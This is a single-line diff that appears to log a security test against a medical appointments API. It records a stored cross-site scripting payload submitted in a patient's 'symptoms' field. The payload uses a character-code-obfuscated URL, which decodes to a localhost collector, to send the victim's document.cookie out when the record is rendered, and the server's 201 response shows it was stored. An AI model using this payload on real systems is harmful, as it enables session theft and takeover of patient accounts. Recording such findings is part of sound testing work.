@@ -1,0 +1,1 @@
+POST /api/appointments (patient_1 bearer) JSON symptoms payload: <img src=x onerror="(new Image()).src=String.fromCharCode(104,116,116,112,58,47,47,108,111,99,97,108,104,111,115,116,58,56,48,48,48,47,99,63,99,61)+encodeURIComponent(document.cookie)">; server returned 201 with appointment id 9.
